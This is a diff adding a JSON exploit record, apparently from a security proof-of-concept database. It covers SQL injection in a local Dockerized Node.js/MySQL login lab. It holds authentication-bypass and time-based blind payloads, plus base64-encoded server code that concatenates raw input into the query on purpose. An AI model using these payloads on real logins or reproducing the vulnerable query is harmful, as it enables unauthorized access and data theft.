@@ -1,0 +1,114 @@
+{
+  "title": "SQL Injection in Dockerized Node.js + EJS + MySQL Web Application",
+  "app": "Node.js (Express) + EJS + MySQL web application",
+  "version": "All builds lacking input sanitization",
+  "platform": [
+    "Linux",
+    "Docker"
+  ],
+  "arch": [],
+  "vulnType": [
+    "SQL Injection",
+    "Authentication Bypass"
+  ],
+  "attackVector": "Web form input (login) — POST /login",
+  "chainStage": [
+    "Initial Access"
+  ],
+  "outcome": [
+    "Authentication Bypass",
+    "Data Exposure"
+  ],
+  "outcomeDetail": "Unauthorized admin/user access without valid credentials; full `users` table retrievable.",
+  "severity": "High",
+  "executiveSummary": "An insecure login form in a Dockerized Node.js (Express) + EJS + MySQL application builds its SQL query by concatenating raw user input instead of using prepared statements, letting an attacker inject SQL through the username/password fields and bypass authentication entirely.",
+  "description": "Root cause: the backend builds the authentication query with unsanitized user input in a raw template string rather than parameterized queries (OWASP A1 - Injection). SQLi has remained in the OWASP Top 10 since its inception and is commonly found in custom-built applications lacking secure coding practices. It is a frequent initial foothold for attackers, used by both beginner and advanced actors, including in automated bot scans against login portals and in chained attacks leading to RCE or file inclusion. Business impact includes unauthorized admin access and data breach, with potential GDPR/PCI-DSS/HIPAA non-compliance if user data is exposed. Exploitability is scored 9.8 (CVSS v3.1), attack complexity Low, likelihood very high in unfiltered systems. Secondary vectors for crafting/replaying the payload: Burp Suite, Postman, browser dev tools. Privilege escalation path: admin dashboard access without credentials; possible session token capture as a persistence mechanism; time-based blind SQLi payloads can be used to evade WAFs.",
+  "prerequisites": [
+    "Attacker must have access to the login page (no authentication needed)",
+    "Basic SQL knowledge",
+    "Application must expose a login form"
+  ],
+  "disclosure": "public",
+  "cve": "",
+  "advisory": "",
+  "licence": "Educational Use Only",
+  "testEnvironment": "Frontend: views/index.ejs (login form). Backend: server.js (Node.js + Express). Database: MySQL, initialized via init.sql. Deployment: Dockerized via docker-compose.yml.",
+  "setupInstructions": "Run the Docker containers:\n```\ndocker-compose up --build\n```\nNavigate to http://localhost:9090",
+  "steps": [
+    {
+      "num": "01",
+      "title": "Start the lab",
+      "action": "Run `docker-compose up --build`, then navigate to http://localhost:9090",
+      "expected": "Docker services are healthy and the login page loads"
+    },
+    {
+      "num": "02",
+      "title": "Submit the injection payload",
+      "action": "Enter the following into the login form:\nUsername: ' OR '1'='1\nPassword: anything\nThen submit.",
+      "expected": "Response says \"Logged in\" — access granted without known credentials"
+    },
+    {
+      "num": "03",
+      "title": "Verify blind/time-based variant",
+      "action": "Enter `' OR SLEEP(5)--` as the username to test for time-based blind SQLi",
+      "expected": "Response is delayed by ~5 seconds, confirming the query executes unsanitized input"
+    }
+  ],
+  "successIndicator": "Response says \"Logged in\" and access is granted to protected routes without valid credentials.",
+  "knownFailureModes": "Fails against a hardened backend using parameterized queries or input sanitization (e.g. mysql2 prepared statements or an ORM such as Sequelize).",
+  "videoUrl": "https://youtu.be/5FfvQw-OLyA",
+  "videoDescription": "",
+  "videoTimestamps": [],
+  "screenshots": [],
+  "files": [
+    {
+      "type": "poc",
+      "name": "index.ejs",
+      "lang": "html",
+      "desc": "Vulnerable login form (views/index.ejs)",
+      "sha256": "",
+      "url": "",
+      "content": "PGZvcm0gbWV0aG9kPSJQT1NUIiBhY3Rpb249Ii9sb2dpbiI+CiAgPGlucHV0IG5hbWU9InVzZXJuYW1lIiB0eXBlPSJ0ZXh0Ij4KICA8aW5wdXQgbmFtZT0icGFzc3dvcmQiIHR5cGU9InBhc3N3b3JkIj4KICA8YnV0dG9uIHR5cGU9InN1Ym1pdCI+TG9naW48L2J1dHRvbj4KPC9mb3JtPg=="
+    },
+    {
+      "type": "poc",
+      "name": "server.js",
+      "lang": "javascript",
+      "desc": "Backend route building the SQL query by string concatenation (server.js)",
+      "sha256": "",
+      "url": "",
+      "content": "YXBwLnBvc3QoJy9sb2dpbicsIChyZXEsIHJlcykgPT4gewogIGNvbnN0IHsgdXNlcm5hbWUsIHBhc3N3b3JkIH0gPSByZXEuYm9keTsKICBjb25zdCBxdWVyeSA9IGBTRUxFQ1QgKiBGUk9NIHVzZXJzIFdIRVJFIHVzZXJuYW1lID0gJyR7dXNlcm5hbWV9JyBBTkQgcGFzc3dvcmQgPSAnJHtwYXNzd29yZH0nYDsKICBkYi5xdWVyeShxdWVyeSwgKGVyciwgcmVzdWx0KSA9PiB7CiAgICBpZiAocmVzdWx0Lmxlbmd0aCA+IDApIHsKICAgICAgcmVzLnNlbmQoIkxvZ2dlZCBpbiIpOwogICAgfSBlbHNlIHsKICAgICAgcmVzLnNlbmQoIkludmFsaWQgY3JlZGVudGlhbHMiKTsKICAgIH0KICB9KTsKfSk7"
+    }
+  ],
+  "resources": [
+    {
+      "type": "docs",
+      "label": "OWASP Top 10 — A1: Injection",
+      "url": "https://owasp.org/www-project-top-ten/",
+      "authors": "",
+      "venue": "",
+      "site": "",
+      "commitHash": "",
+      "directPoc": false,
+      "speaker": "",
+      "conference": "",
+      "slidesUrl": "",
+      "creditedUser": "",
+      "creditedExploit": "",
+      "version": "",
+      "specificUsage": "",
+      "howUsed": "",
+      "whatLearnt": "",
+      "relevance": "",
+      "name": "",
+      "content": ""
+    }
+  ],
+  "reviewedBy": "6abbf1c3ff5a4c584ad7d206",
+  "reviewedAt": "2026-12-21T14:21:38.643Z",
+  "status": "published",
+  "dcApproved": false,
+  "adminNote": "",
+  "vendorNotes": "",
+  "authorUsername": "AdminGhost"
+}
